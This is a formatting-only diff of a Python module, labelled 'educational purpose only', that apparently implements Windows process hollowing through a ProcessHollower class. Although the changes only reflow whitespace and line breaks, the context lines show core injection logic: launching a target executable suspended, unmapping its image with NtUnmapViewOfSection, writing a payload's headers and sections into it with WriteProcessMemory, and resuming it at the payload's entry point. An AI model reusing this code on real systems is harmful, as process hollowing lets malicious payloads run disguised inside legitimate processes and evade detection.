@@ -19,6 +19,7 @@ Usage::
 
 EDUCATIONAL PURPOSE ONLY.
 """
+
 from __future__ import annotations
 
 import ctypes
@@ -54,79 +55,81 @@ IMAGE_NT_OPTIONAL_HDR64_MAGIC = 0x20B
 # ── ctypes structures ────────────────────────────────────────────────
 
 if _IS_WINDOWS:
+
     class STARTUPINFOW(ctypes.Structure):
         _fields_ = [
-            ("cb",              wintypes.DWORD),
-            ("lpReserved",      wintypes.LPWSTR),
-            ("lpDesktop",       wintypes.LPWSTR),
-            ("lpTitle",         wintypes.LPWSTR),
-            ("dwX",             wintypes.DWORD),
-            ("dwY",             wintypes.DWORD),
-            ("dwXSize",         wintypes.DWORD),
-            ("dwYSize",         wintypes.DWORD),
-            ("dwXCountChars",   wintypes.DWORD),
-            ("dwYCountChars",   wintypes.DWORD),
+            ("cb", wintypes.DWORD),
+            ("lpReserved", wintypes.LPWSTR),
+            ("lpDesktop", wintypes.LPWSTR),
+            ("lpTitle", wintypes.LPWSTR),
+            ("dwX", wintypes.DWORD),
+            ("dwY", wintypes.DWORD),
+            ("dwXSize", wintypes.DWORD),
+            ("dwYSize", wintypes.DWORD),
+            ("dwXCountChars", wintypes.DWORD),
+            ("dwYCountChars", wintypes.DWORD),
             ("dwFillAttribute", wintypes.DWORD),
-            ("dwFlags",         wintypes.DWORD),
-            ("wShowWindow",     wintypes.WORD),
-            ("cbReserved2",     wintypes.WORD),
-            ("lpReserved2",     ctypes.POINTER(ctypes.c_byte)),
-            ("hStdInput",       wintypes.HANDLE),
-            ("hStdOutput",      wintypes.HANDLE),
-            ("hStdError",       wintypes.HANDLE),
+            ("dwFlags", wintypes.DWORD),
+            ("wShowWindow", wintypes.WORD),
+            ("cbReserved2", wintypes.WORD),
+            ("lpReserved2", ctypes.POINTER(ctypes.c_byte)),
+            ("hStdInput", wintypes.HANDLE),
+            ("hStdOutput", wintypes.HANDLE),
+            ("hStdError", wintypes.HANDLE),
         ]
 
     class PROCESS_INFORMATION(ctypes.Structure):
         _fields_ = [
-            ("hProcess",    wintypes.HANDLE),
-            ("hThread",     wintypes.HANDLE),
+            ("hProcess", wintypes.HANDLE),
+            ("hThread", wintypes.HANDLE),
             ("dwProcessId", wintypes.DWORD),
-            ("dwThreadId",  wintypes.DWORD),
+            ("dwThreadId", wintypes.DWORD),
         ]
 
     class CONTEXT64(ctypes.Structure):
         """Minimal x86-64 CONTEXT for Rcx (entry point) and Rdx (PEB)."""
+
         _fields_ = [
-            ("P1Home",             ctypes.c_ulonglong),
-            ("P2Home",             ctypes.c_ulonglong),
-            ("P3Home",             ctypes.c_ulonglong),
-            ("P4Home",             ctypes.c_ulonglong),
-            ("P5Home",             ctypes.c_ulonglong),
-            ("P6Home",             ctypes.c_ulonglong),
-            ("ContextFlags",       wintypes.DWORD),
-            ("MxCsr",              wintypes.DWORD),
-            ("SegCs",              wintypes.WORD),
-            ("SegDs",              wintypes.WORD),
-            ("SegEs",              wintypes.WORD),
-            ("SegFs",              wintypes.WORD),
-            ("SegGs",              wintypes.WORD),
-            ("SegSs",              wintypes.WORD),
-            ("EFlags",             wintypes.DWORD),
-            ("Dr0",                ctypes.c_ulonglong),
-            ("Dr1",                ctypes.c_ulonglong),
-            ("Dr2",                ctypes.c_ulonglong),
-            ("Dr3",                ctypes.c_ulonglong),
-            ("Dr6",                ctypes.c_ulonglong),
-            ("Dr7",                ctypes.c_ulonglong),
-            ("Rax",                ctypes.c_ulonglong),
-            ("Rcx",                ctypes.c_ulonglong),
-            ("Rdx",                ctypes.c_ulonglong),
-            ("Rbx",                ctypes.c_ulonglong),
-            ("Rsp",                ctypes.c_ulonglong),
-            ("Rbp",                ctypes.c_ulonglong),
-            ("Rsi",                ctypes.c_ulonglong),
-            ("Rdi",                ctypes.c_ulonglong),
-            ("R8",                 ctypes.c_ulonglong),
-            ("R9",                 ctypes.c_ulonglong),
-            ("R10",                ctypes.c_ulonglong),
-            ("R11",                ctypes.c_ulonglong),
-            ("R12",                ctypes.c_ulonglong),
-            ("R13",                ctypes.c_ulonglong),
-            ("R14",                ctypes.c_ulonglong),
-            ("R15",                ctypes.c_ulonglong),
-            ("Rip",                ctypes.c_ulonglong),
+            ("P1Home", ctypes.c_ulonglong),
+            ("P2Home", ctypes.c_ulonglong),
+            ("P3Home", ctypes.c_ulonglong),
+            ("P4Home", ctypes.c_ulonglong),
+            ("P5Home", ctypes.c_ulonglong),
+            ("P6Home", ctypes.c_ulonglong),
+            ("ContextFlags", wintypes.DWORD),
+            ("MxCsr", wintypes.DWORD),
+            ("SegCs", wintypes.WORD),
+            ("SegDs", wintypes.WORD),
+            ("SegEs", wintypes.WORD),
+            ("SegFs", wintypes.WORD),
+            ("SegGs", wintypes.WORD),
+            ("SegSs", wintypes.WORD),
+            ("EFlags", wintypes.DWORD),
+            ("Dr0", ctypes.c_ulonglong),
+            ("Dr1", ctypes.c_ulonglong),
+            ("Dr2", ctypes.c_ulonglong),
+            ("Dr3", ctypes.c_ulonglong),
+            ("Dr6", ctypes.c_ulonglong),
+            ("Dr7", ctypes.c_ulonglong),
+            ("Rax", ctypes.c_ulonglong),
+            ("Rcx", ctypes.c_ulonglong),
+            ("Rdx", ctypes.c_ulonglong),
+            ("Rbx", ctypes.c_ulonglong),
+            ("Rsp", ctypes.c_ulonglong),
+            ("Rbp", ctypes.c_ulonglong),
+            ("Rsi", ctypes.c_ulonglong),
+            ("Rdi", ctypes.c_ulonglong),
+            ("R8", ctypes.c_ulonglong),
+            ("R9", ctypes.c_ulonglong),
+            ("R10", ctypes.c_ulonglong),
+            ("R11", ctypes.c_ulonglong),
+            ("R12", ctypes.c_ulonglong),
+            ("R13", ctypes.c_ulonglong),
+            ("R14", ctypes.c_ulonglong),
+            ("R15", ctypes.c_ulonglong),
+            ("Rip", ctypes.c_ulonglong),
             # XMM / floating-point area omitted (not needed for hollowing)
-            ("_padding",           ctypes.c_byte * 512),
+            ("_padding", ctypes.c_byte * 512),
         ]
 
 # ── Suitable target executables ───────────────────────────────────────
@@ -236,14 +239,14 @@ class ProcessHollower:
             pi = PROCESS_INFORMATION()
 
             success = kernel32.CreateProcessW(
-                target_exe,        # lpApplicationName
-                None,              # lpCommandLine
-                None,              # lpProcessAttributes
-                None,              # lpThreadAttributes
-                False,             # bInheritHandles
+                target_exe,  # lpApplicationName
+                None,  # lpCommandLine
+                None,  # lpProcessAttributes
+                None,  # lpThreadAttributes
+                False,  # bInheritHandles
                 CREATE_SUSPENDED,  # dwCreationFlags
-                None,              # lpEnvironment
-                None,              # lpCurrentDirectory
+                None,  # lpEnvironment
+                None,  # lpCurrentDirectory
                 ctypes.byref(si),
                 ctypes.byref(pi),
             )
@@ -255,7 +258,8 @@ class ProcessHollower:
             self._process_info = pi
             logger.debug(
                 "Created suspended process PID=%d TID=%d",
-                pi.dwProcessId, pi.dwThreadId,
+                pi.dwProcessId,
+                pi.dwThreadId,
             )
 
             # ── Step 2: Get thread context (Rdx → PEB) ───────────
@@ -289,7 +293,8 @@ class ProcessHollower:
             )
             if status != 0:
                 logger.warning(
-                    "NtUnmapViewOfSection returned NTSTATUS 0x%08x", status,
+                    "NtUnmapViewOfSection returned NTSTATUS 0x%08x",
+                    status,
                 )
                 # Continue anyway — some Windows versions allow re-mapping
 
@@ -345,9 +350,7 @@ class ProcessHollower:
             else:
                 headers_size = struct.unpack_from("<I", payload, opt_hdr_offset + 60)[0]
 
-            header_buf = (ctypes.c_char * headers_size).from_buffer_copy(
-                payload[:headers_size]
-            )
+            header_buf = (ctypes.c_char * headers_size).from_buffer_copy(payload[:headers_size])
             kernel32.WriteProcessMemory(
                 pi.hProcess,
                 ctypes.c_void_p(alloc_base),
@@ -372,7 +375,7 @@ class ProcessHollower:
                     continue
 
                 section_data = (ctypes.c_char * raw_size).from_buffer_copy(
-                    payload[raw_ptr: raw_ptr + raw_size]
+                    payload[raw_ptr : raw_ptr + raw_size]
                 )
                 kernel32.WriteProcessMemory(
                     pi.hProcess,
@@ -410,7 +413,8 @@ class ProcessHollower:
             self._hollowed = True
             logger.info(
                 "Process hollowing complete: PID=%d entry=0x%x",
-                pi.dwProcessId, alloc_base + entry_rva,
+                pi.dwProcessId,
+                alloc_base + entry_rva,
             )
 
             # Close our handles (process keeps running)
